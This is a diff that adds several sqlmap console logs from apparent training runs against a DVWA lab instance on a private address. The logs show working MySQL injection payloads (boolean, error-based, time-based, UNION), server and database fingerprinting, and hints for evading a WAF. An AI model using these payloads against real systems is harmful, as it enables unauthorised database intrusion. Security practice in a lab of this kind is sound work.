@@ -1,0 +1,411 @@
+        ___
+       __H__
+ ___ ___[.]_____ ___ ___  {1.9#stable}
+|_ -| . [(]     | .'| . |
+|___|_  [']_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 20:42:02 /2026-07-03/
+
+[20:42:02] [WARNING] using '/home/h4zelnuts/sqlmap-output' as the output directory
+[20:42:03] [INFO] resuming back-end DBMS 'mysql' 
+[20:42:03] [INFO] testing connection to the target URL
+got a 302 redirect to 'http://192.168.56.102/DVWA/login.php'. Do you want to follow? [Y/n] Y
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: id (GET)
+    Type: boolean-based blind
+    Title: OR boolean-based blind - WHERE or HAVING clause (NOT - MySQL comment)
+    Payload: id=1' OR NOT 3949=3949#&Submit=Submit
+
+    Type: error-based
+    Title: MySQL >= 5.0 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)
+    Payload: id=1' AND (SELECT 7947 FROM(SELECT COUNT(*),CONCAT(0x7178626271,(SELECT (ELT(7947=7947,1))),0x7170707671,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.PLUGINS GROUP BY x)a)-- oZGx&Submit=Submit
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: id=1' AND (SELECT 3028 FROM (SELECT(SLEEP(5)))yjBt)-- DOXH&Submit=Submit
+
+    Type: UNION query
+    Title: MySQL UNION query (NULL) - 2 columns
+    Payload: id=1' UNION ALL SELECT NULL,CONCAT(0x7178626271,0x50654e706d70614942786779654769765769655a7359795755584b7a415658484e634f4c436c5670,0x7170707671)#&Submit=Submit
+---
+[20:42:03] [INFO] the back-end DBMS is MySQL
+web server operating system: Linux Ubuntu
+web application technology: Apache 2.4.58
+back-end DBMS: MySQL >= 5.0 (MariaDB fork)
+[20:42:03] [INFO] fetched data logged to text files under '/home/h4zelnuts/sqlmap-output/192.168.56.102'
+[20:42:03] [WARNING] your sqlmap version is outdated
+
+[*] ending @ 20:42:03 /2026-07-03/
+
+        ___
+       __H__
+ ___ ___[(]_____ ___ ___  {1.9#stable}
+|_ -| . [(]     | .'| . |
+|___|_  [.]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 20:42:33 /2026-07-03/
+
+[20:42:33] [INFO] resuming back-end DBMS 'mysql' 
+[20:42:33] [INFO] testing connection to the target URL
+got a 302 redirect to 'http://192.168.56.102/DVWA/login.php'. Do you want to follow? [Y/n] Y
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: id (GET)
+    Type: boolean-based blind
+    Title: OR boolean-based blind - WHERE or HAVING clause (NOT - MySQL comment)
+    Payload: id=1' OR NOT 1831=1831#&Submit=Submit
+
+    Type: error-based
+    Title: MySQL >= 5.0 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)
+    Payload: id=1' AND (SELECT 6227 FROM(SELECT COUNT(*),CONCAT(0x716a627071,(SELECT (ELT(6227=6227,1))),0x716b626a71,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.PLUGINS GROUP BY x)a)-- hZDj&Submit=Submit
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: id=1' AND (SELECT 9007 FROM (SELECT(SLEEP(5)))qmWG)-- PkQa&Submit=Submit
+
+    Type: UNION query
+    Title: MySQL UNION query (NULL) - 2 columns
+    Payload: id=1' UNION ALL SELECT CONCAT(0x716a627071,0x536d554e667868524b4d56596169495a59487767656b46597665725862736872715552544365526d,0x716b626a71),NULL#&Submit=Submit
+---
+[20:42:33] [INFO] the back-end DBMS is MySQL
+[20:42:33] [INFO] fetching banner
+web server operating system: Linux Ubuntu
+web application technology: Apache 2.4.58
+back-end DBMS operating system: Linux Ubuntu
+back-end DBMS: MySQL >= 5.0 (MariaDB fork)
+banner: '10.11.13-MariaDB-0ubuntu0.24.04.1'
+[20:42:33] [INFO] fetched data logged to text files under '/home/h4zelnuts/.local/share/sqlmap/output/192.168.56.102'
+[20:42:33] [WARNING] your sqlmap version is outdated
+
+[*] ending @ 20:42:33 /2026-07-03/
+
+        ___
+       __H__
+ ___ ___["]_____ ___ ___  {1.9#stable}
+|_ -| . ["]     | .'| . |
+|___|_  [)]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 20:43:00 /2026-07-03/
+
+[20:43:00] [INFO] resuming back-end DBMS 'mysql' 
+[20:43:00] [INFO] testing connection to the target URL
+got a 302 redirect to 'http://192.168.56.102/DVWA/login.php'. Do you want to follow? [Y/n] Y
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: id (GET)
+    Type: boolean-based blind
+    Title: OR boolean-based blind - WHERE or HAVING clause (NOT - MySQL comment)
+    Payload: id=1' OR NOT 1831=1831#&Submit=Submit
+
+    Type: error-based
+    Title: MySQL >= 5.0 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)
+    Payload: id=1' AND (SELECT 6227 FROM(SELECT COUNT(*),CONCAT(0x716a627071,(SELECT (ELT(6227=6227,1))),0x716b626a71,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.PLUGINS GROUP BY x)a)-- hZDj&Submit=Submit
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: id=1' AND (SELECT 9007 FROM (SELECT(SLEEP(5)))qmWG)-- PkQa&Submit=Submit
+
+    Type: UNION query
+    Title: MySQL UNION query (NULL) - 2 columns
+    Payload: id=1' UNION ALL SELECT CONCAT(0x716a627071,0x536d554e667868524b4d56596169495a59487767656b46597665725862736872715552544365526d,0x716b626a71),NULL#&Submit=Submit
+---
+[20:43:00] [INFO] the back-end DBMS is MySQL
+[20:43:00] [INFO] fetching banner
+web server operating system: Linux Ubuntu
+web application technology: Apache 2.4.58
+back-end DBMS operating system: Linux Ubuntu
+back-end DBMS: MySQL >= 5.0 (MariaDB fork)
+banner: '10.11.13-MariaDB-0ubuntu0.24.04.1'
+[20:43:00] [INFO] fetched data logged to text files under '/home/h4zelnuts/.local/share/sqlmap/output/192.168.56.102'
+[20:43:00] [WARNING] your sqlmap version is outdated
+
+[*] ending @ 20:43:00 /2026-07-03/
+
+        ___
+       __H__
+ ___ ___[']_____ ___ ___  {1.9#stable}
+|_ -| . ["]     | .'| . |
+|___|_  ["]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 20:44:46 /2026-07-03/
+
+[20:44:46] [INFO] resuming back-end DBMS 'mysql' 
+[20:44:46] [INFO] testing connection to the target URL
+got a 302 redirect to 'http://192.168.56.102/DVWA/login.php'. Do you want to follow? [Y/n] Y
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: id (GET)
+    Type: boolean-based blind
+    Title: OR boolean-based blind - WHERE or HAVING clause (NOT - MySQL comment)
+    Payload: id=1' OR NOT 1831=1831#&Submit=Submit
+
+    Type: error-based
+    Title: MySQL >= 5.0 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)
+    Payload: id=1' AND (SELECT 6227 FROM(SELECT COUNT(*),CONCAT(0x716a627071,(SELECT (ELT(6227=6227,1))),0x716b626a71,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.PLUGINS GROUP BY x)a)-- hZDj&Submit=Submit
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: id=1' AND (SELECT 9007 FROM (SELECT(SLEEP(5)))qmWG)-- PkQa&Submit=Submit
+
+    Type: UNION query
+    Title: MySQL UNION query (NULL) - 2 columns
+    Payload: id=1' UNION ALL SELECT CONCAT(0x716a627071,0x536d554e667868524b4d56596169495a59487767656b46597665725862736872715552544365526d,0x716b626a71),NULL#&Submit=Submit
+---
+[20:44:46] [INFO] the back-end DBMS is MySQL
+[20:44:46] [INFO] fetching banner
+web server operating system: Linux Ubuntu
+web application technology: Apache 2.4.58
+back-end DBMS operating system: Linux Ubuntu
+back-end DBMS: MySQL >= 5.0 (MariaDB fork)
+banner: '10.11.13-MariaDB-0ubuntu0.24.04.1'
+[20:44:46] [INFO] fetched data logged to text files under '/home/h4zelnuts/.local/share/sqlmap/output/192.168.56.102'
+[20:44:46] [WARNING] your sqlmap version is outdated
+
+[*] ending @ 20:44:46 /2026-07-03/
+
+        ___
+       __H__
+ ___ ___["]_____ ___ ___  {1.9#stable}
+|_ -| . ["]     | .'| . |
+|___|_  ["]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 20:45:27 /2026-07-03/
+
+[20:45:27] [INFO] resuming back-end DBMS 'mysql' 
+[20:45:27] [INFO] testing connection to the target URL
+got a 302 redirect to 'http://192.168.56.102/DVWA/login.php'. Do you want to follow? [Y/n] Y
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: id (GET)
+    Type: boolean-based blind
+    Title: OR boolean-based blind - WHERE or HAVING clause (NOT - MySQL comment)
+    Payload: id=1' OR NOT 1831=1831#&Submit=Submit
+
+    Type: error-based
+    Title: MySQL >= 5.0 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)
+    Payload: id=1' AND (SELECT 6227 FROM(SELECT COUNT(*),CONCAT(0x716a627071,(SELECT (ELT(6227=6227,1))),0x716b626a71,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.PLUGINS GROUP BY x)a)-- hZDj&Submit=Submit
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: id=1' AND (SELECT 9007 FROM (SELECT(SLEEP(5)))qmWG)-- PkQa&Submit=Submit
+
+    Type: UNION query
+    Title: MySQL UNION query (NULL) - 2 columns
+    Payload: id=1' UNION ALL SELECT CONCAT(0x716a627071,0x536d554e667868524b4d56596169495a59487767656b46597665725862736872715552544365526d,0x716b626a71),NULL#&Submit=Submit
+---
+[20:45:27] [INFO] the back-end DBMS is MySQL
+[20:45:27] [INFO] fetching banner
+web server operating system: Linux Ubuntu
+web application technology: Apache 2.4.58
+back-end DBMS operating system: Linux Ubuntu
+back-end DBMS: MySQL >= 5.0 (MariaDB fork)
+banner: '10.11.13-MariaDB-0ubuntu0.24.04.1'
+[20:45:27] [INFO] fetched data logged to text files under '/home/h4zelnuts/.local/share/sqlmap/output/192.168.56.102'
+[20:45:27] [WARNING] your sqlmap version is outdated
+
+[*] ending @ 20:45:27 /2026-07-03/
+
+        ___
+       __H__
+ ___ ___[,]_____ ___ ___  {1.9#stable}
+|_ -| . ["]     | .'| . |
+|___|_  ["]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[20:45:42] [WARNING] your sqlmap version is outdated
+        ___
+       __H__
+ ___ ___["]_____ ___ ___  {1.9#stable}
+|_ -| . [.]     | .'| . |
+|___|_  [(]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 20:46:44 /2026-07-03/
+
+[20:46:44] [INFO] flushing session file
+[20:46:44] [INFO] testing connection to the target URL
+got a 302 redirect to 'http://192.168.56.102/DVWA/login.php'. Do you want to follow? [Y/n] Y
+[20:46:44] [INFO] checking if the target is protected by some kind of WAF/IPS
+[20:46:44] [INFO] testing if the target URL content is stable
+[20:46:45] [WARNING] GET parameter 'id' does not appear to be dynamic
+[20:46:46] [WARNING] heuristic (basic) test shows that GET parameter 'id' might not be injectable
+[20:46:47] [INFO] testing for SQL injection on GET parameter 'id'
+[20:46:47] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[20:46:50] [INFO] testing 'Boolean-based blind - Parameter replace (original value)'
+[20:46:50] [INFO] testing 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)'
+[20:46:50] [INFO] testing 'PostgreSQL AND error-based - WHERE or HAVING clause'
+[20:46:50] [INFO] testing 'Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause (IN)'
+[20:46:51] [INFO] testing 'Oracle AND error-based - WHERE or HAVING clause (XMLType)'
+[20:46:51] [INFO] testing 'Generic inline queries'
+[20:46:51] [INFO] testing 'PostgreSQL > 8.1 stacked queries (comment)'
+[20:46:51] [INFO] testing 'Microsoft SQL Server/Sybase stacked queries (comment)'
+[20:46:52] [INFO] testing 'Oracle stacked queries (DBMS_PIPE.RECEIVE_MESSAGE - comment)'
+[20:46:52] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind (query SLEEP)'
+[20:46:52] [INFO] testing 'PostgreSQL > 8.1 AND time-based blind'
+[20:46:54] [INFO] testing 'Microsoft SQL Server/Sybase time-based blind (IF)'
+[20:46:57] [INFO] testing 'Oracle AND time-based blind'
+it is recommended to perform only basic UNION tests if there is not at least one other (potential) technique found. Do you want to reduce the number of requests? [Y/n] Y
+[20:46:58] [INFO] testing 'Generic UNION query (NULL) - 1 to 10 columns'
+[20:46:59] [WARNING] GET parameter 'id' does not seem to be injectable
+[20:46:59] [WARNING] GET parameter 'Submit' does not appear to be dynamic
+[20:46:59] [WARNING] heuristic (basic) test shows that GET parameter 'Submit' might not be injectable
+[20:46:59] [INFO] testing for SQL injection on GET parameter 'Submit'
+[20:47:00] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[20:47:01] [INFO] testing 'Boolean-based blind - Parameter replace (original value)'
+[20:47:01] [INFO] testing 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)'
+[20:47:01] [INFO] testing 'PostgreSQL AND error-based - WHERE or HAVING clause'
+[20:47:02] [INFO] testing 'Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause (IN)'
+[20:47:02] [INFO] testing 'Oracle AND error-based - WHERE or HAVING clause (XMLType)'
+[20:47:03] [INFO] testing 'Generic inline queries'
+[20:47:03] [INFO] testing 'PostgreSQL > 8.1 stacked queries (comment)'
+[20:47:05] [INFO] testing 'Microsoft SQL Server/Sybase stacked queries (comment)'
+[20:47:07] [INFO] testing 'Oracle stacked queries (DBMS_PIPE.RECEIVE_MESSAGE - comment)'
+[20:47:08] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind (query SLEEP)'
+[20:47:08] [INFO] testing 'PostgreSQL > 8.1 AND time-based blind'
+[20:47:09] [INFO] testing 'Microsoft SQL Server/Sybase time-based blind (IF)'
+[20:47:09] [INFO] testing 'Oracle AND time-based blind'
+[20:47:09] [INFO] testing 'Generic UNION query (NULL) - 1 to 10 columns'
+[20:47:10] [WARNING] GET parameter 'Submit' does not seem to be injectable
+[20:47:10] [CRITICAL] all tested parameters do not appear to be injectable. Try to increase values for '--level'/'--risk' options if you wish to perform more tests. If you suspect that there is some kind of protection mechanism involved (e.g. WAF) maybe you could try to use option '--tamper' (e.g. '--tamper=space2comment') and/or switch '--random-agent'
+[20:47:10] [WARNING] your sqlmap version is outdated
+
+[*] ending @ 20:47:10 /2026-07-03/
+
+        ___
+       __H__
+ ___ ___[(]_____ ___ ___  {1.9#stable}
+|_ -| . [']     | .'| . |
+|___|_  [.]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 20:48:17 /2026-07-03/
+
+[20:48:17] [INFO] flushing session file
+[20:48:17] [INFO] testing connection to the target URL
+got a 302 redirect to 'http://192.168.56.102/DVWA/login.php'. Do you want to follow? [Y/n] Y
+[20:48:17] [INFO] checking if the target is protected by some kind of WAF/IPS
+[20:48:17] [INFO] testing if the target URL content is stable
+[20:48:18] [WARNING] GET parameter 'id' does not appear to be dynamic
+[20:48:18] [WARNING] heuristic (basic) test shows that GET parameter 'id' might not be injectable
+[20:48:18] [INFO] testing for SQL injection on GET parameter 'id'
+[20:48:18] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[20:48:22] [INFO] testing 'Boolean-based blind - Parameter replace (original value)'
+[20:48:22] [INFO] testing 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)'
+[20:48:23] [INFO] testing 'PostgreSQL AND error-based - WHERE or HAVING clause'
+[20:48:23] [INFO] testing 'Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause (IN)'
+[20:48:23] [INFO] testing 'Oracle AND error-based - WHERE or HAVING clause (XMLType)'
+[20:48:23] [INFO] testing 'Generic inline queries'
+[20:48:23] [INFO] testing 'PostgreSQL > 8.1 stacked queries (comment)'
+[20:48:24] [INFO] testing 'Microsoft SQL Server/Sybase stacked queries (comment)'
+[20:48:24] [INFO] testing 'Oracle stacked queries (DBMS_PIPE.RECEIVE_MESSAGE - comment)'
+[20:48:24] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind (query SLEEP)'
+[20:48:26] [INFO] testing 'PostgreSQL > 8.1 AND time-based blind'
+[20:48:26] [INFO] testing 'Microsoft SQL Server/Sybase time-based blind (IF)'
+[20:48:26] [INFO] testing 'Oracle AND time-based blind'
+it is recommended to perform only basic UNION tests if there is not at least one other (potential) technique found. Do you want to reduce the number of requests? [Y/n] Y
+[20:48:27] [INFO] testing 'Generic UNION query (NULL) - 1 to 10 columns'
+[20:48:28] [WARNING] GET parameter 'id' does not seem to be injectable
+[20:48:28] [WARNING] GET parameter 'Submit' does not appear to be dynamic
+[20:48:28] [WARNING] heuristic (basic) test shows that GET parameter 'Submit' might not be injectable
+[20:48:28] [INFO] testing for SQL injection on GET parameter 'Submit'
+[20:48:28] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[20:48:29] [INFO] testing 'Boolean-based blind - Parameter replace (original value)'
+[20:48:29] [INFO] testing 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)'
+[20:48:31] [INFO] testing 'PostgreSQL AND error-based - WHERE or HAVING clause'
+[20:48:31] [INFO] testing 'Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause (IN)'
+[20:48:31] [INFO] testing 'Oracle AND error-based - WHERE or HAVING clause (XMLType)'
+[20:48:32] [INFO] testing 'Generic inline queries'
+[20:48:32] [INFO] testing 'PostgreSQL > 8.1 stacked queries (comment)'
+[20:48:32] [INFO] testing 'Microsoft SQL Server/Sybase stacked queries (comment)'
+[20:48:33] [INFO] testing 'Oracle stacked queries (DBMS_PIPE.RECEIVE_MESSAGE - comment)'
+[20:48:33] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind (query SLEEP)'
+[20:48:33] [INFO] testing 'PostgreSQL > 8.1 AND time-based blind'
+[20:48:34] [INFO] testing 'Microsoft SQL Server/Sybase time-based blind (IF)'
+[20:48:34] [INFO] testing 'Oracle AND time-based blind'
+[20:48:35] [INFO] testing 'Generic UNION query (NULL) - 1 to 10 columns'
+[20:48:36] [WARNING] GET parameter 'Submit' does not seem to be injectable
+[20:48:36] [CRITICAL] all tested parameters do not appear to be injectable. Try to increase values for '--level'/'--risk' options if you wish to perform more tests. If you suspect that there is some kind of protection mechanism involved (e.g. WAF) maybe you could try to use option '--tamper' (e.g. '--tamper=space2comment') and/or switch '--random-agent'
+[20:48:36] [WARNING] your sqlmap version is outdated
+
+[*] ending @ 20:48:36 /2026-07-03/
+
+        ___
+       __H__
+ ___ ___[']_____ ___ ___  {1.9#stable}
+|_ -| . [)]     | .'| . |
+|___|_  [']_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 20:49:13 /2026-07-03/
+
+[20:49:13] [INFO] flushing session file
+[20:49:13] [INFO] testing connection to the target URL
+got a 302 redirect to 'http://192.168.56.102/DVWA/login.php'. Do you want to follow? [Y/n] Y
+[20:49:13] [INFO] checking if the target is protected by some kind of WAF/IPS
+[20:49:13] [INFO] testing if the target URL content is stable
+[20:49:14] [WARNING] GET parameter 'id' does not appear to be dynamic
+[20:49:14] [WARNING] heuristic (basic) test shows that GET parameter 'id' might not be injectable
+[20:49:14] [INFO] testing for SQL injection on GET parameter 'id'
+[20:49:14] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[20:49:14] [INFO] testing 'Boolean-based blind - Parameter replace (original value)'
+[20:49:14] [INFO] testing 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)'
+[20:49:14] [INFO] testing 'PostgreSQL AND error-based - WHERE or HAVING clause'
+[20:49:15] [INFO] testing 'Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause (IN)'
+[20:49:15] [INFO] testing 'Oracle AND error-based - WHERE or HAVING clause (XMLType)'
+[20:49:16] [INFO] testing 'Generic inline queries'
+[20:49:17] [INFO] testing 'PostgreSQL > 8.1 stacked queries (comment)'
+[20:49:17] [INFO] testing 'Microsoft SQL Server/Sybase stacked queries (comment)'
+[20:49:17] [INFO] testing 'Oracle stacked queries (DBMS_PIPE.RECEIVE_MESSAGE - comment)'
+[20:49:18] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind (query SLEEP)'
+[20:49:18] [INFO] testing 'PostgreSQL > 8.1 AND time-based blind'
+[20:49:19] [INFO] testing 'Microsoft SQL Server/Sybase time-based blind (IF)'
+[20:49:19] [INFO] testing 'Oracle AND time-based blind'
+it is recommended to perform only basic UNION tests if there is not at least one other (potential) technique found. Do you want to reduce the number of requests? [Y/n] Y
+[20:49:19] [INFO] testing 'Generic UNION query (NULL) - 1 to 10 columns'
+[20:49:20] [WARNING] GET parameter 'id' does not seem to be injectable
+[20:49:20] [WARNING] GET parameter 'Submit' does not appear to be dynamic
+[20:49:20] [WARNING] heuristic (basic) test shows that GET parameter 'Submit' might not be injectable
+[20:49:20] [INFO] testing for SQL injection on GET parameter 'Submit'
+[20:49:20] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[20:49:23] [INFO] testing 'Boolean-based blind - Parameter replace (original value)'
+[20:49:23] [INFO] testing 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)'
+[20:49:23] [INFO] testing 'PostgreSQL AND error-based - WHERE or HAVING clause'
+[20:49:24] [INFO] testing 'Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause (IN)'
+[20:49:24] [INFO] testing 'Oracle AND error-based - WHERE or HAVING clause (XMLType)'
+[20:49:25] [INFO] testing 'Generic inline queries'
+[20:49:25] [INFO] testing 'PostgreSQL > 8.1 stacked queries (comment)'
+[20:49:25] [INFO] testing 'Microsoft SQL Server/Sybase stacked queries (comment)'
+[20:49:25] [INFO] testing 'Oracle stacked queries (DBMS_PIPE.RECEIVE_MESSAGE - comment)'
+[20:49:26] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind (query SLEEP)'
+[20:49:26] [INFO] testing 'PostgreSQL > 8.1 AND time-based blind'
+[20:49:27] [INFO] testing 'Microsoft SQL Server/Sybase time-based blind (IF)'
+[20:49:27] [INFO] testing 'Oracle AND time-based blind'
+[20:49:27] [INFO] testing 'Generic UNION query (NULL) - 1 to 10 columns'
+[20:49:28] [WARNING] GET parameter 'Submit' does not seem to be injectable
+[20:49:28] [CRITICAL] all tested parameters do not appear to be injectable. Try to increase values for '--level'/'--risk' options if you wish to perform more tests. If you suspect that there is some kind of protection mechanism involved (e.g. WAF) maybe you could try to use option '--tamper' (e.g. '--tamper=space2comment') and/or switch '--random-agent'
+[20:49:28] [WARNING] your sqlmap version is outdated
+
+[*] ending @ 20:49:28 /2026-07-03/
+
